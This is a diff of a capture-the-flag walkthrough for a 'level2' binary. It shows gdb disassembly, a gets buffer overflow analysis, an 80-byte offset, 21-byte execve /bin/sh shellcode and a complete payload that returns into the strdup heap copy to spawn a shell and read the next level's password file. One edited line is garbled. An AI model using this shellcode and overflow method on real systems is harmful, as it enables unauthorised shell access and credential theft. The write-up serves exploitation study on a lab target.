@@ -37,14 +37,14 @@ ls -la
 ```
 
 > ```
->total 17
->dr-xr-x---+ 1 level2 level2   80 Mar  6  2016 .
->dr-x--x--x  1 root   root    340 Sep 23  2015 ..
->-rw-r--r--  1 level2 level2  220 Apr  3  2012 .bash_logout
->-rw-r--r--  1 level2 level2 3530 Sep 23  2015 .bashrc
->-rwsr-s---+ 1 level3 users  5403 Mar  6  2016 level2
->-rw-r--r--+ 1 level2 level2   65 Sep 23  2015 .pass
->-rw-r--r--  1 level2 level2  675 Apr  3  2012 .profile
+> total 17
+> dr-xr-x---+ 1 level2 level2   80 Mar  6  2016 .
+> dr-x--x--x  1 root   root    340 Sep 23  2015 ..
+> -rw-r--r--  1 level2 level2  220 Apr  3  2012 .bash_logout
+> -rw-r--r--  1 level2 level2 3530 Sep 23  2015 .bashrc
+> -rwsr-s---+ 1 level3 users  5403 Mar  6  2016 level2
+> -rw-r--r--+ 1 level2 level2   65 Sep 23  2015 .pass
+> -rw-r--r--  1 level2 level2  675 Apr  3  2012 .profile
 > ```
 
 
@@ -56,10 +56,7 @@ gdb -q ./level2
 info function
 ```
 
-> ```asm
-> All defined functions:
-> 
-> Non-debugging symbols:
+> ```
 > 0x08048358  _init
 > 0x080483a0  printf
 > 0x080483a0  printf@plt
@@ -92,112 +89,113 @@ info function
 > - p
 > - main
 
-#### Step 3:
 
+#### Step 3:
 
 - Let's disassemble those functions:
 
 ```bash
+set pagination off
 disassemble p
 disassemble main
 ```
 
 >```asm
 > Dump of assembler code for function p:
->    0x080484d4 <+0>:   push   %ebp
->    0x080484d5 <+1>:   mov    %esp,%ebp
->    0x080484d7 <+3>:   sub    $0x68,%esp
->    0x080484da <+6>:   mov    0x8049860,%eax
->    0x080484df <+11>:  mov    %eax,(%esp)
->    0x080484e2 <+14>:  call   0x80483b0 <fflush@plt>
->    0x080484e7 <+19>:  lea    -0x4c(%ebp),%eax
->    0x080484ea <+22>:  mov    %eax,(%esp)
->    0x080484ed <+25>:  call   0x80483c0 <gets@plt>
->    0x080484f2 <+30>:  mov    0x4(%ebp),%eax
->    0x080484f5 <+33>:  mov    %eax,-0xc(%ebp)
->    0x080484f8 <+36>:  mov    -0xc(%ebp),%eax
->    0x080484fb <+39>:  and    $0xb0000000,%eax
->    0x08048500 <+44>:  cmp    $0xb0000000,%eax
->    0x08048505 <+49>:  jne    0x8048527 <p+83>
->    0x08048507 <+51>:  mov    $0x8048620,%eax
->    0x0804850c <+56>:  mov    -0xc(%ebp),%edx
->    0x0804850f <+59>:  mov    %edx,0x4(%esp)
->    0x08048513 <+63>:  mov    %eax,(%esp)
->    0x08048516 <+66>:  call   0x80483a0 <printf@plt>
->    0x0804851b <+71>:  movl   $0x1,(%esp)
->    0x08048522 <+78>:  call   0x80483d0 <_exit@plt>
->    0x08048527 <+83>:  lea    -0x4c(%ebp),%eax
->    0x0804852a <+86>:  mov    %eax,(%esp)
->    0x0804852d <+89>:  call   0x80483f0 <puts@plt>
->    0x08048532 <+94>:  lea    -0x4c(%ebp),%eax
->    0x08048535 <+97>:  mov    %eax,(%esp)            ; buffer for strdup
->    0x08048538 <+100>: call   0x80483e0 <strdup@plt>
->    0x0804853d <+105>: leave  
->    0x0804853e <+106>: ret    
+>     0x080484d4 <+0>:   push   %ebp
+>     0x080484d5 <+1>:   mov    %esp,%ebp
+>     0x080484d7 <+3>:   sub    $0x68,%esp
+>     0x080484da <+6>:   mov    0x8049860,%eax
+>     0x080484df <+11>:  mov    %eax,(%esp)
+>     0x080484e2 <+14>:  call   0x80483b0 <fflush@plt>
+>     0x080484e7 <+19>:  lea    -0x4c(%ebp),%eax
+>     0x080484ea <+22>:  mov    %eax,(%esp)
+>     0x080484ed <+25>:  call   0x80483c0 <gets@plt>
+>     0x080484f2 <+30>:  mov    0x4(%ebp),%eax
+>     0x080484f5 <+33>:  mov    %eax,-0xc(%ebp)
+>     0x080484f8 <+36>:  mov    -0xc(%ebp),%eax
+>     0x080484fb <+39>:  and    $0xb0000000,%eax
+>     0x08048500 <+44>:  cmp    $0xb0000000,%eax
+>     0x08048505 <+49>:  jne    0x8048527 <p+83>
+>     0x08048507 <+51>:  mov    $0x8048620,%eax
+>     0x0804850c <+56>:  mov    -0xc(%ebp),%edx
+>     0x0804850f <+59>:  mov    %edx,0x4(%esp)
+>     0x08048513 <+63>:  mov    %eax,(%esp)
+>     0x08048516 <+66>:  call   0x80483a0 <printf@plt>
+>     0x0804851b <+71>:  movl   $0x1,(%esp)
+>     0x08048522 <+78>:  call   0x80483d0 <_exit@plt>
+>     0x08048527 <+83>:  lea    -0x4c(%ebp),%eax
+>     0x0804852a <+86>:  mov    %eax,(%esp)
+>     0x0804852d <+89>:  call   0x80483f0 <puts@plt>
+>     0x08048532 <+94>:  lea    -0x4c(%ebp),%eax
+>     0x08048535 <+97>:  mov    %eax,(%esp)            ; buffer for strdup
+>     0x08048538 <+100>: call   0x80483e0 <strdup@plt>
+>     0x0804853d <+105>: leave
+>     0x0804853e <+106>: ret
 > ```
->
 >  Here we can see the function `strdup` who duplicate the `gets` value and store it on the heap. So if we inject some shell command to `gets` and overflow his buffer to change the return address to the `strdup` value we should be able to exec our malicious shell code.
->
-> ```
+
+
+> ```asm
 > Dump of assembler code for function main:
->    0x0804853f <+0>:  push   %ebp
->    0x08048540 <+1>:  mov    %esp,%ebp
->    0x08048542 <+3>:  and    $0xfffffff0,%esp
->    0x08048545 <+6>:  call   0x80484d4 <p>
->    0x0804854a <+11>: leave  
->    0x0804854b <+12>: ret    
+>     0x0804853f <+0>:  push   %ebp
+>     0x08048540 <+1>:  mov    %esp,%ebp
+>     0x08048542 <+3>:  and    $0xfffffff0,%esp
+>     0x08048545 <+6>:  call   0x80484d4 <p>
+>     0x0804854a <+11>: leave
+>     0x0804854b <+12>: ret
 > End of assembler dump.
 > ```
 > Here the only purpose of the `main` function is to call the `p` function.
->
 
 
 #### Step 4:
 
-- calculate the offset to overflow the buffer and overwrite the return address with the address of `strdup` value with the same method as level1. This give us a `80` bytes offset.
+- We can calculate the offset to overflow the buffer and overwrite the return address with the address of `strdup` value with the same method as level1. This give us a `80` bytes offset.
 
-And to have the address of `strdup` value we can use `gdb` to find it:
+- To get the address of `strdup`'s result, we can use `gdb`:
 ```bash
-echo -ne "ABCD" > /tmp/a && gdb -q level2
+echo -n "ABCD" > /tmp/2
+gdb -q level2
 b strdup
-run < /tmp/a
+run < /tmp/2
 finish
 x $eax
 ```
 
-```
-(gdb) x $eax
-0x804a008:	0x44434241
-```
+> ```
+> 0x804a008:	0x44434241
+> ```
 
-the address of `strdup` value is `0x44434241`. That's mean we can use this address to overwrite the return address and execute our shellcode.
 
 #### Step 5:
 
-- Now that we have the offset, we have to create a shellcode to execute `/bin/sh` on 21 bytes.
-
+- Now that we have the offset, we have to use a shellcode to execute `/bin/sh`. Here is one that is 21 bytes long:
 ```
 \x31\xc9\xf7\xe1\x51\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\xb0\x0b\xcd\x80
 ```
 
-Add to this code 59 characters to make it 80 bytes long. and add the address of `strdup` value to overwrite the return address. The final payload will look like this:
-
+- We add to this code 59 characters to make it 80 bytes long.<br>
+  We also add the address of `strdup` value to overwrite the return address. The final payload will look like this:
 ```bash
-echo -e '\x31\xc9\xf7\xe1\x51\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\xb0\x0b\xcd\x80AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x08\xa0\x04\x08' > /tmp/a
+echo -e '\x31\xc9\xf7\xe1\x51\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\xb0\x0b\xcd\x80AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x08\xa0\x04\x08' > /tmp/2
 ```
 
-and then we can use `cat` to send the payload to the `level2` binary:
-
+- To let the  then we can use `cat` to send the payload to the `level2` binary:
 ```bash
-cat /tmp/a - | ./level2
+cat /tmp/2 - | ./level2
 ```
 
-And inside the program:
+
+#### Step 6:
+
+- Inside the program:
 ```bash
 cat /home/user/level3/.pass
 ```
 
 And we have the flag!
+
 
 <br>
 
